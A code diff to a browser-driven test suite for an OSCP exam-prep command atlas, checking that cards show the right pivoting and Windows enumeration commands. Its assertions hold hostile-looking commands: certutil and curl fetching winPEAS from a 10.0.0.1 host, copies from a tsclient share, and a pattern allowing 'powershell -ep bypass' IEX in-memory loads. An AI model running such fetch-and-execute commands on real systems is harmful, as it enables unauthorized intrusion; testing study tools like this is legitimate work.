@@ -200,7 +200,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
 
     # ── sectioned card: route picker, headings, numbering, folded fallbacks ──
     js("""localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');state.workspaces[0].os='windows';save();fields();
-          phase='Reference: Pivoting & Tunneling';renderAll();
+          phase='AD Set: 4 Pivot';renderAll();
           document.querySelector('.task-card[data-id="v3-pivot-0"]').classList.remove('collapsed')""")
     page.wait_for_timeout(700)
     C = '.task-card[data-id="v3-pivot-0"]'
@@ -354,7 +354,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('no && chaining on the low-priv card', not any('&&' in c for c, _, _ in lp))
     chk('a Kali-only card shows no badges', js("phase='AD Set: 6 Spray & Paths';renderAll();return document.querySelectorAll('#checks .kali-badge').length") == 0)
     # route pickers default to the box's Access
-    js("""phase='Reference: Pivoting & Tunneling';renderAll();document.querySelector('.task-card[data-id="v3-pivot-0"]').classList.remove('collapsed')""")
+    js("""phase='AD Set: 4 Pivot';renderAll();document.querySelector('.task-card[data-id="v3-pivot-0"]').classList.remove('collapsed')""")
     page.wait_for_timeout(600)
     on = js("""return [...document.querySelectorAll('.task-card[data-id="v3-pivot-0"] .access-chip.on')].map(c=>c.textContent+(c.classList.contains('from-box')?'*':''))""")
     chk('Ligolo defaults to the evil-winrm route from the box', on == ['WIN · evil-winrm*'], str(on))
@@ -367,7 +367,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     on = js("""return [...document.querySelectorAll('.task-card[data-id="v3-sa-postlinux"] .access-chip.on')].map(c=>c.textContent)""")
     chk('the Linux root card defaults to SSH creds on a box set to SSH', on == ['SSH creds / key (from Kali)'], str(on))
     js("state.active=0;save();fields()")
-    on = js("""phase='Reference: Pivoting & Tunneling';renderAll();return [...document.querySelectorAll('.task-card[data-id="v3-pivot-0"] .access-chip.on')].map(c=>c.textContent)""")
+    on = js("""phase='AD Set: 4 Pivot';renderAll();return [...document.querySelectorAll('.task-card[data-id="v3-pivot-0"] .access-chip.on')].map(c=>c.textContent)""")
     chk('picks are per box: MS01 keeps its own "all routes"', on == ['all routes'], str(on))
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');localStorage.removeItem('oscp-atlas-shell')")
 
@@ -416,9 +416,9 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('WinPEAS card on an RDP box: echo %TEMP%, Remmina, the tsclient copy, the file check, then the run',
         w['on'] == ['RDP'] and w['steps'][1] == 'cmd /c "echo %TEMP%"' and w['steps'][2] == '' and w['steps'][3] == 'cmd /c "copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe"'
         and w['steps'][4] == 'cmd /c "if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][5] == 'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"', str(w['steps'][:6]))
-    chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, upload/download or Invoke-Binary',
+    chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, upload/download, Invoke-Binary or an IEX in-memory load',
         js("""const L=data.find(i=>i.id==='v3-sa-37').alternatives.filter(a=>!a.step&&a.env!=='kali');
-            return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|upload |download |Invoke-Binary |powershell -ep bypass -c "IEX)/.test(a.cmd))"""))
+            return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|upload |download |Invoke-Binary |powershell -ep bypass -c "IEX|IEX\\()/.test(a.cmd))"""))
     chk('no FIRST LOOK: the card opens on a pointer step to Situational awareness, then TRANSFER',
         js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');const b=c.querySelector('.cmd-list > .cmd-block.cmd-step');
             return !!b&&/Situational awareness first \\(Task 1\\)/.test(b.textContent)&&!!b.querySelector('.step-links button')
@@ -476,7 +476,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and any(c.startswith('cmd /c "curl http://10.0.0.1:8081/winPEASx64.exe -o ') for c, _ in sb['fold'])
         and any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEAS.bat') and 'AV' in t for c, t in sb['fold'])
         and not any('Seatbelt.exe' in c or 'sb.exe' in c for c in sb['steps'])
-        and any('Seatbelt' in c and 'extra context' in t for c, t in sb['fold'])
+        and any('Seatbelt' in c and ('winPEAS missed' in t or 'extra context' in t) for c, t in sb['fold'])
         and any(c == 'cmd /c "%TEMP%\\sb.exe -group=user > %TEMP%\\sb.txt 2>&1"' for c, _ in sb['fold']),
         str(sb['steps']))
     chk('no dir-based file check left on any card',
